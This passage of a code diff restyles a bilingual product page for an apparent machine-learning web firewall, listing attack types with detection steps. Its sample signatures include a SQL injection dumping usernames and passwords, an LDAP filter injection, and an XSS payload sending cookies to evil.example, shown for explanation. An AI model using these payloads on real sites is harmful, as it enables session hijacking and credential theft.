+            ? ["Flow telemetry measures abnormal packet duration and idle inter-arrival times.", "L4 XGBoost differentiates Slowloris/Hulk patterns from normal browsing.", "Rate limiter drops stalled connections and records the source IP."]
+            : ["Telemetri flow mendeteksi durasi koneksi tak wajar dan jeda paket lambat.", "Model XGBoost L4 membedakan pola Slowloris/Hulk dari trafik normal.", "Rate limiter memutus koneksi menggantung dan mencatat IP sumber."]
+        },
+        {
+          key: "sqli",
+          name: "SQL Injection (SQLi)",
+          short: "SQL Injection",
+          color: "#7C3AED",
+          bg: "#F5F3FF",
+          border: "#DDD6FE",
+          layer: "Gateway L2 · TF-IDF XGBoost WAF",
+          response: "HTTP 403 Forbidden",
+          desc: LANG === "en"
+            ? "Malicious SQL fragments injected into query parameters, forms, or headers to manipulate database queries, bypass login authentication, or exfiltrate sensitive records."
+            : "Penyisipan perintah SQL berbahaya ke parameter URL, formulir, atau header untuk memanipulasi query basis data, melewati autentikasi, atau mencuri data sensitif.",
+          sample: "/login?user=admin' UNION SELECT 1,username,password FROM users--",
+          steps: LANG === "en"
+            ? ["WAF normalizes and URL-decodes incoming query strings and request bodies.", "TF-IDF XGBoost L7 model scores SQL injection probability within milliseconds.", "Request is intercepted with HTTP 403 before ever reaching the origin database."]
+            : ["WAF menormalisasi dan men-decode query string serta body permintaan masuk.", "Model TF-IDF XGBoost L7 menilai probabilitas SQL Injection dalam hitungan milidetik.", "Permintaan langsung ditolak dengan HTTP 403 sebelum menyentuh basis data asal."]
+        },
+        {
+          key: "xss",
+          name: "Cross-Site Scripting (XSS)",
+          short: "XSS",
+          color: "#D97706",
+          bg: "#FFFBEB",
+          border: "#FDE68A",
+          layer: "Gateway L2 · TF-IDF XGBoost WAF",
+          response: "HTTP 403 Forbidden",
+          desc: LANG === "en"
+            ? "Injection of malicious JavaScript payloads into web inputs that execute inside other users' browsers to hijack sessions, steal cookies, or deface views."
+            : "Penyuntikan skrip JavaScript berbahaya ke input web yang berjalan di peramban pengguna lain untuk membajak sesi, mencuri cookie, atau memanipulasi tampilan halaman.",
+          sample: "/search?q=<img src=x onerror=fetch('https://evil.example/?c='+document.cookie)>",
+          steps: LANG === "en"
+            ? ["Payload inspector scans parameters for script tags, event handlers, and encoded vectors.", "XGBoost L7 classifies reflected and stored XSS attempts with confidence scoring.", "Gateway returns HTTP 403 and logs sanitized evidence to the SOC dashboard."]
+            : ["Inspektor muatan memindai tag skrip, event handler, dan vektor tersandi.", "XGBoost L7 mengklasifikasikan percobaan XSS lengkap dengan skor keyakinan.", "Gateway mengembalikan HTTP 403 dan mencatat bukti aman di dashboard SOC."]
+        },
+        {
+          key: "ldap",
+          name: "LDAP & XPath Injection",
+          short: "LDAP & XPath",
+          color: "#DB2777",
+          bg: "#FDF2F8",
+          border: "#FBCFE8",
+          layer: "Gateway L2 · Custom L7 Classifier",
+          response: "HTTP 403 Forbidden",
+          desc: LANG === "en"
+            ? "Crafted filter expressions targeting directory services (LDAP) or XML query engines (XPath) to bypass authentication predicates or enumerate hidden directory entries."
+            : "Manipulasi ekspresi filter pada layanan direktori (LDAP) atau query XML (XPath) untuk melewati logika autentikasi maupun membaca entri direktori tersembunyi.",
+          sample: "/directory?user=*)(|(uid=*))(&(password=*",
+          steps: LANG === "en"
+            ? ["Custom L7 class inspects boolean filter operators and XML axis expressions.", "Detects malformed LDAP/XPath predicates in query strings and POST bodies.", "Intercepts the request with HTTP 403 and alerts analysts via SOC & Telegram."]
+            : ["Kelas deteksi kustom L7 memeriksa operator filter boolean dan ekspresi sumbu XML.", "Mendeteksi predikat LDAP/XPath manipulatif di query string maupun body POST.", "Memblokir permintaan dengan HTTP 403 serta meneruskan peringatan ke SOC & Telegram."]
+        },
+        {
+          key: "portscan",
+          name: "PortScan & Reconnaissance",
+          short: "PortScan",
+          color: "#0284C7",
+          bg: "#F0F9FF",
+          border: "#BAE6FD",
+          layer: "Network L4 · CIC-IDS2017 XGBoost",
+          response: "Alert & IP Watchlist",
+          desc: LANG === "en"
+            ? "Automated probing across multiple TCP/UDP ports or hidden web routes to map running services, software versions, and potential entry points before exploitation."
+            : "Pemindaian otomatis terhadap berbagai port TCP/UDP maupun path sensitif guna memetakan layanan aktif, versi perangkat lunak, dan celah masuk sebelum eksploitasi.",
+          sample: "SYN probe sweep across ports 22, 80, 443, 3306, 5432, 8080 (< 1.2s)",
+          steps: LANG === "en"
+            ? ["Live sniffer aggregates short-lived connection probes per source host.", "L4 XGBoost identifies high-cardinality port sweep signatures.", "Logs reconnaissance alert and flags the source IP for proactive blocking."]
+            : ["Live sniffer mengumpulkan pola probe koneksi singkat per IP sumber.", "XGBoost L4 mengenali ciri pemindaian banyak port dalam jendela waktu sempit.", "Mencatat peringatan reconnaissance dan menandai IP untuk pemblokiran proaktif."]
+        },
+        {
+          key: "brute",
+          name: "Brute Force & Credential Stuffing",
+          short: "Brute Force",
+          color: "#4338CA",
+          bg: "#EEF2FF",
+          border: "#C7D2FE",
+          layer: "Self-Defense + L4 XGBoost",
+          response: "Rate Limit / Account Lockout",
+          desc: LANG === "en"
+            ? "High-frequency automated login attempts testing password dictionaries or leaked credential pairs against authentication portals and API endpoints."
+            : "Percobaan login otomatis berfrekuensi tinggi menggunakan kamus kata sandi atau daftar kredensial bocor terhadap portal autentikasi dan endpoint API.",
+          sample: "POST /login  (repeated 401 failures from single IP across 30s window)",
+          steps: LANG === "en"
+            ? ["Authentication monitor tracks consecutive failed logins per IP and email.", "Self-defense engine escalates suspicious brute-force bursts automatically.", "Throttles abusive clients and notifies administrators with source telemetry."]
+            : ["Pemantau autentikasi melacak kegagalan login beruntun per IP dan akun.", "Mesin self-defense otomatis menaikkan status saat pola brute force terdeteksi.", "Membatasi klien penyerang dan memberi notifikasi lengkap ke administrator."]
+        }
+      ];
 
-    var activeIdx = 0;
-    var tabsEl = document.getElementById("atk-tabs");
-    var stageEl = document.getElementById("atk-stage");
-    var nextBtn = document.getElementById("atk-next-btn");
+      var activeIdx = 0;
+      var tabsEl = document.getElementById("atk-tabs");
+      var stageEl = document.getElementById("atk-stage");
+      var nextBtn = document.getElementById("atk-next-btn");
 
-    function render() {
-      tabsEl.innerHTML = ATTACKS.map(function(a, i) {
-        var active = i === activeIdx;
-        var style = active
-          ? "background:" + a.color + ";border-color:" + a.color + ";color:#FFFFFF;"
-          : "";
-        return '<button type="button" class="atk-tab ' + (active ? "active" : "") + '" data-idx="' + i + '" style="' + style + '">' +
-          '<span class="dot" style="background:' + (active ? "#FFFFFF" : a.color) + '"></span>' +
-          a.short +
-        "</button>";
-      }).join("");
+      function render() {
+        tabsEl.innerHTML = ATTACKS.map(function (a, i) {
+          var active = i === activeIdx;
+          var style = active
+            ? "background:" + a.color + ";border-color:" + a.color + ";color:#FFFFFF;"
+            : "";
+          return '<button type="button" class="atk-tab ' + (active ? "active" : "") + '" data-idx="' + i + '" style="' + style + '">' +
+            '<span class="dot" style="background:' + (active ? "#FFFFFF" : a.color) + '"></span>' +
+            a.short +
+            "</button>";
+        }).join("");
 
-      var cur = ATTACKS[activeIdx];
-      var stepsHtml = cur.steps.map(function(st, idx) {
-        return '<div class="atk-step">' +
-          '<span class="atk-step-num" style="background:' + cur.color + '">' + (idx + 1) + '</span>' +
-          '<div style="font-size:13.5px;color:#0C1A16;line-height:1.5;">' + st + '</div>' +
-        '</div>';
-      }).join("");
+        var cur = ATTACKS[activeIdx];
+        var stepsHtml = cur.steps.map(function (st, idx) {
+          return '<div class="atk-step">' +
+            '<span class="atk-step-num" style="background:' + cur.color + '">' + (idx + 1) + '</span>' +
+            '<div style="font-size:13.5px;color:#0C1A16;line-height:1.5;">' + st + '</div>' +
+            '</div>';
+        }).join("");
 
-      stageEl.innerHTML =
-        '<div class="atk-card" style="border-color:' + cur.border + ';">' +
+        stageEl.innerHTML =
+          '<div class="atk-card" style="border-color:' + cur.border + ';">' +
           '<div>' +
-            '<div style="display:inline-flex;align-items:center;gap:8px;padding:5px 12px;border-radius:999px;background:' + cur.bg + ';border:1px solid ' + cur.border + ';color:' + cur.color + ';font-size:12px;font-weight:700;margin-bottom:14px;">' +
-              '<span style="width:8px;height:8px;border-radius:50%;background:' + cur.color + ';"></span>' +
-              cur.layer +
-            '</div>' +
-            '<h3 style="font-size:24px;font-weight:700;color:#0C1A16;margin-bottom:10px;">' + cur.name + '</h3>' +
-            '<p style="font-size:14.5px;color:#425B53;line-height:1.65;">' + cur.desc + '</p>' +
-            '<div class="atk-steps">' + stepsHtml + '</div>' +
+          '<div style="display:inline-flex;align-items:center;gap:8px;padding:5px 12px;border-radius:999px;background:' + cur.bg + ';border:1px solid ' + cur.border + ';color:' + cur.color + ';font-size:12px;font-weight:700;margin-bottom:14px;">' +
+          '<span style="width:8px;height:8px;border-radius:50%;background:' + cur.color + ';"></span>' +
+          cur.layer +
           '</div>' +
-        '</div>' +
-        '<div class="atk-visual-panel">' +
+          '<h3 style="font-size:24px;font-weight:700;color:#0C1A16;margin-bottom:10px;">' + cur.name + '</h3>' +
+          '<p style="font-size:14.5px;color:#425B53;line-height:1.65;">' + cur.desc + '</p>' +
+          '<div class="atk-steps">' + stepsHtml + '</div>' +
+          '</div>' +
+          '</div>' +
+          '<div class="atk-visual-panel">' +
           '<div>' +
-            '<div style="display:flex;align-items:center;justify-content:space-between;gap:10px;">' +
-              '<span class="mono" style="font-size:11px;color:#9BB8AC;text-transform:uppercase;letter-spacing:0.08em;">' + (LANG === "en" ? "ILLUSTRATIVE SIGNATURE" : "CONTOH POLA SERANGAN") + '</span>' +
-              '<span class="mono" style="font-size:11px;padding:3px 10px;border-radius:999px;background:' + cur.color + ';color:#FFFFFF;font-weight:700;">' + cur.short + '</span>' +
-            '</div>' +
-            '<div class="atk-code-box" style="color:#ECFDF5;border-left:3px solid ' + cur.color + ';">' +
-              '<div style="font-size:10.5px;color:#79998C;margin-bottom:6px;"># ' + (LANG === "en" ? "Simulated inspection sample" : "Sampel ilustrasi inspeksi") + '</div>' +
-              cur.sample.replace(/</g, "&lt;").replace(/>/g, "&gt;") +
-            '</div>' +
+          '<div style="display:flex;align-items:center;justify-content:space-between;gap:10px;">' +
+          '<span class="mono" style="font-size:11px;color:#9BB8AC;text-transform:uppercase;letter-spacing:0.08em;">' + (LANG === "en" ? "ILLUSTRATIVE SIGNATURE" : "CONTOH POLA SERANGAN") + '</span>' +
+          '<span class="mono" style="font-size:11px;padding:3px 10px;border-radius:999px;background:' + cur.color + ';color:#FFFFFF;font-weight:700;">' + cur.short + '</span>' +
+          '</div>' +
+          '<div class="atk-code-box" style="color:#ECFDF5;border-left:3px solid ' + cur.color + ';">' +
+          '<div style="font-size:10.5px;color:#79998C;margin-bottom:6px;"># ' + (LANG === "en" ? "Simulated inspection sample" : "Sampel ilustrasi inspeksi") + '</div>' +
+          cur.sample.replace(/</g, "&lt;").replace(/>/g, "&gt;") +
+          '</div>' +
           '</div>' +
           '<div style="display:flex;flex-direction:column;gap:10px;">' +
-            '<div style="display:flex;justify-content:space-between;padding:12px 14px;border-radius:12px;background:rgba(255,255,255,0.06);font-size:12.5px;">' +
-              '<span style="color:#9BB8AC;">' + (LANG === "en" ? "Color Token" : "Kode Warna") + '</span>' +
-              '<span class="mono" style="color:#FFFFFF;font-weight:700;display:inline-flex;align-items:center;gap:6px;"><i style="width:10px;height:10px;border-radius:3px;background:' + cur.color + ';display:inline-block;"></i>' + cur.color + '</span>' +
-            '</div>' +
-            '<div style="display:flex;justify-content:space-between;padding:12px 14px;border-radius:12px;background:rgba(255,255,255,0.06);font-size:12.5px;">' +
-              '<span style="color:#9BB8AC;">' + (LANG === "en" ? "Gateway Action" : "Tindakan Gateway") + '</span>' +
-              '<span class="mono" style="color:#34D399;font-weight:700;">' + cur.response + '</span>' +
-            '</div>' +
+          '<div style="display:flex;justify-content:space-between;padding:12px 14px;border-radius:12px;background:rgba(255,255,255,0.06);font-size:12.5px;">' +
+          '<span style="color:#9BB8AC;">' + (LANG === "en" ? "Color Token" : "Kode Warna") + '</span>' +
+          '<span class="mono" style="color:#FFFFFF;font-weight:700;display:inline-flex;align-items:center;gap:6px;"><i style="width:10px;height:10px;border-radius:3px;background:' + cur.color + ';display:inline-block;"></i>' + cur.color + '</span>' +
           '</div>' +
-        '</div>';
+          '<div style="display:flex;justify-content:space-between;padding:12px 14px;border-radius:12px;background:rgba(255,255,255,0.06);font-size:12.5px;">' +
+          '<span style="color:#9BB8AC;">' + (LANG === "en" ? "Gateway Action" : "Tindakan Gateway") + '</span>' +
+          '<span class="mono" style="color:#34D399;font-weight:700;">' + cur.response + '</span>' +
+          '</div>' +
+          '</div>' +
+          '</div>';
 
-      Array.prototype.forEach.call(tabsEl.querySelectorAll(".atk-tab"), function(btn) {
-        btn.addEventListener("click", function() {
-          activeIdx = parseInt(btn.getAttribute("data-idx"), 10);
+        Array.prototype.forEach.call(tabsEl.querySelectorAll(".atk-tab"), function (btn) {
+          btn.addEventListener("click", function () {
+            activeIdx = parseInt(btn.getAttribute("data-idx"), 10);
+            render();
+          });
+        });
+      }
+
+      if (nextBtn) {
+        nextBtn.addEventListener("click", function () {
+          activeIdx = (activeIdx + 1) % ATTACKS.length;
           render();
         });
-      });
-    }
-
-    if (nextBtn) {
-      nextBtn.addEventListener("click", function() {
-        activeIdx = (activeIdx + 1) % ATTACKS.length;
-        render();
-      });
-    }
-    render();
-  })();
+      }
+      render();
+    })();
   </script>
 </body>
+
 </html>
